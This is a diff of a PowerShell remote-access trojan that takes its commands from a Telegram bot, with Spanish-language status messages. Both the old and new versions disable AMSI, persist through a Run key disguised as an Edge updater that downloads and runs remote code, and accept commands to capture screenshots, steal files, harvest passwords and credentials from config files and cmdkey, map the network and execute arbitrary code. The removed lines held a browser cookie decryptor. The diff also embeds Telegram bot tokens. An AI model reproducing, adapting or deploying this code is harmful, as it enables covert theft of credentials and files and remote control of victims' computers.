@@ -1,8 +1,9 @@
-param($tk='9043164522:AAH4s8wLgYkizDDFdNrYyATArztZeZrA2vQ',$c='8850750237',$JM=20)
+param($tk='9168329703:AAHGI_s-inMnNNnr_1i_3WxdtuDMA5CkfRM',$c='8850750237',$JM=20)
 $ErrorActionPreference=$ProgressPreference='SilentlyContinue'
 [Net.ServicePointManager]::SecurityProtocol=3072
 try{$a=[Ref].Assembly.GetType('System.Management.Automation.Amsi'+'Utils');$a.GetField('amsi'+'InitFailed','NonPublic,Static').SetValue($null,$true)}catch{}
-$TG='https://api.telegram'+'.org/bot';$CU="$env:SystemRoot\System32\curl.exe"
+$TG='https://api.telegram'+'.org/bot'
+$CU="$env:SystemRoot\System32\curl.exe"
 $U='https://raw.githubusercontent.com/leorik13-booba/static/main/checkon4.txt'
 $mx=New-Object Threading.Mutex($false,'TgB1');if(-not $mx.WaitOne(0)){exit}
 $d="$env:LOCALAPPDATA\Microsoft\EdgeUpdate";New-Item -ItemType Directory -Force $d|Out-Null
@@ -10,30 +11,9 @@ $o="$d\off";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
 try{New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -PropertyType String -Force -Value ('conhost.exe --headless -- powershell -w h -nop -c "iex(iwr '''+$U+''' -UseBasicParsing).Content"')|Out-Null}catch{}
 function T($x){if(-not $x){$x='ok'};$i=0;while($i -lt $x.Length){&$CU -s --max-time 60 --data-urlencode "chat_id=$c" --data-urlencode "text=$($x.Substring($i,[Math]::Min(3500,$x.Length-$i)))" "$TG$tk/sendMessage"|Out-Null;$i+=3500;Start-Sleep -m 400}}
 function G($p){&$CU -s --max-time 120 -F "chat_id=$c" -F "document=@$p" "$TG$tk/sendDocument"|Out-Null}
-function LS($p){try{(Get-ChildItem $p -Force -EA 0|%{"$($_.LastWriteTime) $($_.Length) $($_.Name)"}) -join "`n"}catch{"ERR $_"}}
-function CFG{$a=@();foreach($p in "$env:APPDATA","$env:LOCALAPPDATA",'C:\ProgramData','C:\Program Files','C:\Program Files (x86)'){Get-ChildItem $p -Recurse -Depth 3 -File -Include *.udl,*.ini,*.cfg,*.config -EA 0|%{try{$t=Get-Content $_.FullName -Raw -EA 0;if($t -match 'password|data source'){$a+="== "+$_.FullName;$a+=($t -split "`n"|?{$_ -match 'password|source|user|server'}|%{$_.Trim()})}}catch{}}};if($a){$a -join "`n"}else{'nada'}}
-function CRED{((cmdkey /list 2>&1|Out-String)+(net use 2>&1|Out-String)+((Get-ChildItem C:\ -Include *.rdp -Recurse -EA 0|%{$_.FullName}) -join "`n"))}
-function CK{
- $s="$env:PUBLIC\sq.exe";$j="$d\ck.json";$r=@()
- $bd=@(@('chrome',"$env:LOCALAPPDATA\Google\Chrome\User Data"),@('edge',"$env:LOCALAPPDATA\Microsoft\Edge\User Data"))
- foreach($b in $bd){if(-not(Test-Path $b[1])){continue}
-  $ls="$($b[1])\Local State";$ck="$($b[1])\Default\Network\Cookies"
-  if(-not(Test-Path $ck)){continue}
-  $k=Get-Content $ls -Raw|ConvertFrom-Json
-  $ek=[Convert]::FromBase64String($k.os_crypt.encrypted_key).[5..($k.os_crypt.encrypted_key.Length)]
-  $ek=[Convert]::FromBase64String($k.os_crypt.encrypted_key);$ek=$ek[5..($ek.Length-1)]
-  $key=[Security.Cryptography.ProtectedData]::Unprotect($ek,$null,'CurrentUser')
-  Copy-Item $ck "$d\c.db" -Force
-  $rows=&$s "$d\c.db" -json "select host_key,name,hex(encrypted_value) e,path,is_secure,expires_utc from cookies"|ConvertFrom-Json
-  foreach($x in $rows){try{$ev=[Convert]::FromHexString($x.e);$v=''
-   if($ev[0] -eq 118){$iv=$ev[3..14];$tag=$ev[($ev.Length-16)..($ev.Length-1)];$ct=$ev[15..($ev.Length-17)]
-    $p=[AG]::D($key,$iv,$ct,$tag);$v=[Text.Encoding]::UTF8.GetString($p).TrimEnd([char]0)}
-   $r+=[pscustomobject]@{domain=$x.host_key;name=$x.name;value=$v;path=$x.path;secure=[bool]$x.is_secure;httpOnly=$false}
-  }catch{}}
- }
- $r|ConvertTo-Json -Depth 3|Set-Content $j -Encoding UTF8
- G $j
-}
+function LS($p){$a=@();Get-ChildItem $p -Force -EA 0|%{$a+="$($_.LastWriteTime) $($_.Length) $($_.Name)"};$a -join "`n"}
+function CFG{$a=@();foreach($p in "$env:APPDATA","$env:LOCALAPPDATA",'C:\ProgramData','C:\Program Files'){Get-ChildItem $p -Recurse -File -EA 0|?{$_.Extension -match '^\.(udl|ini|cfg|config)$'}|%{try{$t=Get-Content $_.FullName -Raw -EA 0;if($t -match 'password|data source'){$a+="== "+$_.FullName;$a+=($t -split "`n"|?{$_ -match 'password|source|user|server'}|%{$_.Trim()})}}catch{}}};if($a){$a -join "`n"}else{'nada'}}
+function CRED{$a=@();$a+=(cmdkey /list 2>&1|Out-String);$a+=(net use 2>&1|Out-String);$a+=(Get-ChildItem C:\ -Include *.rdp -Recurse -EA 0|%{$_.FullName});$a -join "`n"}
 Start-Sleep (Get-Random -Max $JM)
 T "vivo: $env:COMPUTERNAME / $env:USERNAME / $([Environment]::OSVersion.VersionString)"
 while($true){
@@ -44,22 +24,20 @@ if("$($u.message.chat.id)" -ne "$c"){continue}
 $x=$u.message.text;if(-not $x){continue}
 switch -regex ($x){
 '^die'{T 'chau';Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name EdgeUpd -EA 0;exit;break}
-'^ss'{T 'ok';try{Add-Type -AssemblyName System.Windows.Forms,System.Drawing;$b=[Windows.Forms.SystemInformation]::VirtualScreen;$g=New-Object Drawing.Bitmap $b.Width,$b.Height;[Drawing.Graphics]::FromImage($g).CopyFromScreen($b.Left,$b.Top,0,0,$g.Size);$p="$d\s.jpg";$g.Save($p,[Drawing.Imaging.ImageFormat]::Jpeg);$g.Dispose();G $p;Remove-Item $p -Force}catch{T "ERR $_"};break}
-'^ls (.+)'{T (LS $matches[1].Trim('"').Trim());break}
-'^get (.+)'{G $matches[1].Trim('"').Trim();break}
-'^put (\S+) (.+)'{&$CU -s -o $matches[2].Trim('"').Trim() $matches[1];T 'ok';break}
+'^ss'{try{Add-Type -AssemblyName System.Windows.Forms,System.Drawing;$b=[Windows.Forms.SystemInformation]::VirtualScreen;$g=New-Object Drawing.Bitmap $b.Width,$b.Height;[Drawing.Graphics]::FromImage($g).CopyFromScreen($b.Left,$b.Top,0,0,$g.Size);$p="$d\s.jpg";$g.Save($p,[Drawing.Imaging.ImageFormat]::Jpeg);$g.Dispose();G $p;Remove-Item $p -Force}catch{T "ERR $_"};break}
+'^ls (.+)'{T (LS ($matches[1] -replace '"',''));break}
+'^get (.+)'{G ($matches[1] -replace '"','');break}
+'^put (\S+) (.+)'{&$CU -s -o ($matches[2] -replace '"','') $matches[1];T 'ok';break}
 '^run (\S+)'{&$CU -s -o "$d\k.ps1" $matches[1];Start-Process conhost.exe -ArgumentList "--headless -- powershell -w h -nop -c `"iex(gc '$d\k.ps1' -Raw)`"" -WindowStyle Hidden;T 'ok';break}
 '^cfg'{T 'ok';T (CFG);break}
 '^cred'{T (CRED);break}
 '^shares'{T ((net share 2>&1|Out-String)+(net view 2>&1|Out-String));break}
 '^hosts'{T (arp -a 2>&1|Out-String);break}
 '^who'{T ((whoami /priv 2>&1|Out-String)+(quser 2>&1|Out-String));break}
-'^ck'{T 'ok';CK;break}
-'^esent (.+)\|(.+)'{T (esentutl /y /vss $matches[1].Trim() /d $matches[2].Trim() 2>&1|Out-String);break}
-'^zip (.+)\|(.+)'{T (7zr.exe a "-p$($matches[2].Trim())" -mhe=on "$($matches[1].Trim()).7z" $matches[1].Trim() 2>&1|Out-String);break}
+'^esent (.+)\|(.+)'{T (esentutl /y /vss $matches[1] /d $matches[2] 2>&1|Out-String);break}
+'^zip (.+)\|(.+)'{T (7zr.exe a "-p$($matches[2])" -mhe=on "$($matches[1]).7z" $matches[1] 2>&1|Out-String);break}
 '^sleep (\d+)'{Start-Sleep $matches[1];T 'dormi';break}
 default{$y=try{(Invoke-Expression $x 2>&1|Out-String)}catch{"ERR: "+$_.Exception.Message};if(-not $y){$y='(sin salida)'};T $y}
 }
 }
 Start-Sleep (Get-Random -Min 25 -Max 70)
-}
